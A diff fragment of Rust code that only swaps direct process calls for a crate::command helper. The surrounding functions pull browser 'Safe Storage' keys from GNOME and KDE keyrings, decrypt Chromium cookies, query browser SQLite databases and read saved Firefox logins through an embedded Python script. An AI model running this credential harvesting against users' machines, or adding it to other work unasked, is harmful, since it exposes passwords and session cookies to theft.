@@ -188,7 +188,7 @@ pub(super) fn chromium_decrypt_cookie_value(keys: &[[u8; 16]], hex_blob: &str, h
 pub(super) fn chromium_secret_keys() -> Vec<[u8; 16]> {
     let mut passwords: Vec<String> = Vec::new();
     for app in ["chrome", "chromium", "brave", "Brave", "google-chrome"] {
-        if let Ok(out) = std::process::Command::new("secret-tool")
+        if let Ok(out) = crate::command("secret-tool")
             .args(["lookup", "application", app])
             .stdout(std::process::Stdio::piped()).stderr(std::process::Stdio::null()).output()
         {
@@ -203,7 +203,7 @@ pub(super) fn chromium_secret_keys() -> Vec<[u8; 16]> {
     for app in ["Chrome", "Chromium", "Brave"] {
         let folder = format!("{app} Keys");
         let entry = format!("{app} Safe Storage");
-        if let Ok(out) = std::process::Command::new("kwallet-query")
+        if let Ok(out) = crate::command("kwallet-query")
             .args(["-r", &entry, "-f", &folder, "kdewallet"])
             .stdout(std::process::Stdio::piped()).stderr(std::process::Stdio::null()).output()
         {
@@ -219,7 +219,7 @@ pub(super) fn chromium_secret_keys() -> Vec<[u8; 16]> {
 }
 
 pub(super) fn sqlite_json(db: &std::path::Path, sql: &str) -> Vec<serde_json::Value> {
-    let Ok(output) = std::process::Command::new("sqlite3").args(["-json", &db.to_string_lossy(), sql]).output() else { return Vec::new() };
+    let Ok(output) = crate::command("sqlite3").args(["-json", &db.to_string_lossy(), sql]).output() else { return Vec::new() };
     serde_json::from_slice::<Vec<serde_json::Value>>(&output.stdout).unwrap_or_default()
 }
 
@@ -391,7 +391,7 @@ for e in data.get("logins", []):
         out.append([e.get("hostname", ""), vals[0], vals[1]])
 sys.stdout.write(json.dumps(out))
 "#;
-        let Ok(output) = std::process::Command::new("python3")
+        let Ok(output) = crate::command("python3")
             .args(["-I", "-c", script, &ffdir.to_string_lossy(), &ffdir.join("logins.json").to_string_lossy()])
             .output() else { return 0 };
         if !output.status.success() { return 0; }
@@ -460,7 +460,7 @@ sys.stdout.write(json.dumps(out))
             }
             let db_path = tmpdir.join("db");
             let query_json = |sql: &str| -> Vec<serde_json::Value> {
-                let output = std::process::Command::new("sqlite3")
+                let output = crate::command("sqlite3")
                     .args(["-json", &db_path.to_string_lossy(), sql])
                     .output();
                 match output.ok().and_then(|o| serde_json::from_slice::<Vec<serde_json::Value>>(&o.stdout).ok()) {
